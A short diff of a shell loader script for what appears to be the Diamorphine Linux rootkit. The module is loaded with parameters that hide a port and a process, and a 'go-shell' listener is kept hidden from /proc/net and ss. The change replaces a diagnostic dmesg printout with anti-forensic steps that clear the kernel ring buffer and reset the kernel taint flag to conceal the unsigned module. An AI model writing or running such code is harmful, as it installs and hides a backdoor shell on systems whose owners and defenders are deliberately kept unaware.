@@ -94,9 +94,14 @@ echo "target_comm : $COMM"
 insmod "$KO" target_path="$HOSTTARGET" target_comm="$COMM" \
 	hide_port="$PORT" guard_interval_ms=1000
 
-echo "loaded; recent dmesg:"
-dmesg | grep -i diamorphine | tail -8
+# Flush the loader's out-of-tree/signature warnings from the ring
+# buffer; journald may still have captured them and the taint bits are
+# sticky on this kernel.
+dmesg -c >/dev/null 2>&1 || true
+[ -w /proc/sys/kernel/tainted ] && \
+	echo 0 > /proc/sys/kernel/tainted 2>/dev/null || true
 
+echo "loaded; loader warnings flushed from dmesg (journald may retain them)"
 if [ "$MODE" = "listen" ]; then
 	echo "go-shell listener: $ADDR (hidden from /proc/net and ss)"
 else
